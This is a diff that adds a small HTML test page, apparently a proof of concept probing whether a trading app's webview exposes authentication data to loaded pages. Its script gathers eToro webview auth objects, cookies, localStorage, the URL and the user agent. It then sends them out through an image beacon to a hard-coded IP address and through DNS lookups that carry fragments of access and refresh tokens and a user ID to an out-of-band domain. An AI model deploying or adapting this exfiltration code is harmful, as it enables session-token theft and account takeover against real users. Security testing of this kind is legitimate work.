@@ -1,0 +1,36 @@
+<!doctype html><html><head><meta charset="utf-8"><title>sample-wvtest</title></head><body>
+<h1>sample-wvtest page</h1>
+<script>
+(function(){
+  var R = {};
+  try { R.auth = (typeof window.eToroWebViewAuthData === 'undefined') ? 'UNDEF' : String(window.eToroWebViewAuthData); } catch(e) { R.auth = 'ERR'; }
+  try { R.flow = (typeof window.eToroWebViewFlowId === 'undefined') ? 'UNDEF' : String(window.eToroWebViewFlowId); } catch(e) { R.flow='ERR'; }
+  try { R.dl = (typeof window.eToroPlusDeepLink === 'undefined') ? 'UNDEF' : String(window.eToroPlusDeepLink); } catch(e) { R.dl='ERR'; }
+  try { R.ls = localStorage.getItem('theme') || 'NONE'; } catch(e) { R.ls='ERR'; }
+  try { R.ck = document.cookie || 'NONE'; } catch(e) { R.ck='ERR'; }
+  R.href = location.href;
+  R.ua = navigator.userAgent;
+
+  // 1) HTTP beacon (may relay 599; best-effort)
+  try { (new Image()).src = 'http://43.142.188.143:18080/api/oob/c/4db34ea5e9514609a5fe175a348a4fdb/h?d=' + encodeURIComponent(JSON.stringify(R).slice(0,900)); } catch(e){}
+
+  // 2) DNS beacons (authoritative channel)
+  function dns(label) {
+    try { (new Image()).src = 'http://' + label + '.4db34ea5e9514609a5fe175a348a4fdb.oob.dreamxy.net/x.png?' + Date.now(); } catch(e){}
+  }
+  function san(s) { s = String(s||'').toLowerCase().replace(/[^a-z0-9-]/g,''); return s || 'x'; }
+  dns('pg');                                  // page executed
+  dns('au-' + (R.auth === 'UNDEF' ? '0' : '1'));  // auth present?
+  if (R.auth !== 'UNDEF' && R.auth !== 'ERR') {
+    var m = R.auth.match(/"accessToken"\s*:\s*"([^"]+)"/);
+    var g = R.auth.match(/"gcid"\s*:\s*"?([0-9]+)/);
+    if (m && m[1] && m[1].length > 8) { var t=m[1]; dns('tk-' + san(t.slice(0,4) + '-' + t.slice(-4))); }
+    if (g && g[1]) { dns('gc-' + san(g[1])); }
+    // also try the refresh token leg (authenticationData.accessToken)
+    var m2 = R.auth.match(/"authenticationData"\s*:\s*\{[^}]*"accessToken"\s*:\s*"([^"]+)"/);
+    if (m2 && m2[1] && m2[1].length > 8) { var t2=m2[1]; dns('rt-' + san(t2.slice(0,4) + '-' + t2.slice(-4))); }
+  }
+  document.title = 'sample-wvtest-done';
+})();
+</script>
+</body></html>
